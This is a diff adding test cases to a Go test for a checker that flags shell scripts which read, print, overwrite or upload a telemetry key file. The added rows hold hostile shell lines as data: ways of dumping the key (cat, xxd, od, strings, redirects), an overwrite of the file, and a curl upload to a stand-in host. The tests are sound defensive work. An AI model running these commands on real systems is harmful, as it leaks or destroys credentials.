@@ -1292,6 +1292,10 @@ func TestTelemetrySwitchNeverReadsTheKeyFile(t *testing.T) {
 func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 	t.Parallel()
 
+	// keyFile is the assignment the switch itself makes, so a row below reaches the file through the variable the
+	// script builds rather than through the path it spells.
+	const keyFile = "key_file=\"${SHIFT2EU_OTELCOL_ENV:-/etc/shift2eu/otelcol.env}\"\n"
+
 	cases := []struct {
 		name   string
 		script string
@@ -1339,6 +1343,108 @@ func TestTelemetryKeyFileReadProblemsBites(t *testing.T) {
 			script: "base64 /etc/shift2eu/otelcol.env\n",
 			want:   true,
 			why:    "an encoded key is still the key, and one line of it fits in a log",
+		},
+		{
+			name:   "a command substitution inside double quotes reads the file through the variable",
+			script: keyFile + "key=\"$(cat \"${key_file}\")\"\n",
+			want:   true,
+			why:    "the shell expands the substitution inside the quotes, so the line runs cat on the key file as the bare command does",
+		},
+		{
+			name:   "a command substitution inside double quotes names the file itself",
+			script: "echo \"$(cat /etc/shift2eu/otelcol.env)\"\n",
+			want:   true,
+			why:    "a substitution prints what it reads, so the key reaches the output the enclosing quotes only decorate",
+		},
+		{
+			name:   "a backtick substitution reads the file through the variable",
+			script: keyFile + "k=`cat \"${key_file}\"`\n",
+			want:   true,
+			why:    "a backtick runs the same program as `$(...)`, so the line reads the key as the other substitution forms do",
+		},
+		{
+			name:   "bash's $(<file) reads the variable's file",
+			script: keyFile + "key=$(<\"${key_file}\")\n",
+			want:   true,
+			why:    "$(<file) is bash's read of the file with no program named, so the key lands in the variable",
+		},
+		{
+			name:   "bash's quoted $(<file) reads the variable's file",
+			script: keyFile + "key=\"$(<\"${key_file}\")\"\n",
+			want:   true,
+			why:    "the quotes around the substitution change nothing about the read",
+		},
+		{
+			name:   "an input redirect on a file descriptor reads the variable's file",
+			script: keyFile + "exec 3<\"${key_file}\"\n",
+			want:   true,
+			why:    "the descriptor stays open on the key file, so any later command can read it",
+		},
+		{
+			name:   "an input redirect attached to the command reads the variable's file",
+			script: keyFile + "cat<\"${key_file}\"\n",
+			want:   true,
+			why:    "bash reads the attached redirect as cat's input, and cat prints what it reads",
+		},
+		{
+			name:   "mapfile's input redirect reads the variable's file",
+			script: keyFile + "mapfile -t k <\"${key_file}\"\n",
+			want:   true,
+			why:    "mapfile reads a line per array element, so the key is in the array",
+		},
+		{
+			name:   "tr's input redirect reads the variable's file",
+			script: keyFile + "tr -d '\\r' <\"${key_file}\"\n",
+			want:   true,
+			why:    "tr prints what it translates, so the key's characters reach standard output",
+		},
+		{
+			name:   "an output redirect attached to the key file writes it",
+			script: keyFile + "printf x >\"${key_file}\"\n",
+			want:   true,
+			why:    "the redirect opens the key file for writing, which destroys the key the switch only tests for",
+		},
+		{
+			name:   "the two commands joined by && with no spaces run the reader",
+			script: keyFile + "[ -f \"${key_file}\" ]&&cat \"${key_file}\"\n",
+			want:   true,
+			why:    "the test's success runs the cat, and bash needs no spaces around `&&`",
+		},
+		{
+			name:   "xxd reads the variable's file",
+			script: keyFile + "xxd \"${key_file}\"\n",
+			want:   true,
+			why:    "a hex dump of the key is the key",
+		},
+		{
+			name:   "od reads the variable's file",
+			script: keyFile + "od -c \"${key_file}\"\n",
+			want:   true,
+			why:    "a character dump of the key is the key",
+		},
+		{
+			name:   "tee's input redirect reads the variable's file",
+			script: keyFile + "tee x <\"${key_file}\"\n",
+			want:   true,
+			why:    "tee prints its input as well as writing it, so the key reaches the pane",
+		},
+		{
+			name:   "strings reads the variable's file",
+			script: keyFile + "strings \"${key_file}\"\n",
+			want:   true,
+			why:    "the file's printable runs hold the key",
+		},
+		{
+			name:   "readarray's input redirect reads the variable's file",
+			script: keyFile + "readarray k <\"${key_file}\"\n",
+			want:   true,
+			why:    "readarray is mapfile's other name and reads the key into an array",
+		},
+		{
+			name:   "curl's @ argument uploads the variable's file",
+			script: keyFile + "curl --data-binary @\"${key_file}\" http://x\n",
+			want:   true,
+			why:    "curl reads the file the @ names and sends it out of the VM",
 		},
 		{
 			name:   "a word that only holds a program's name as a substring",
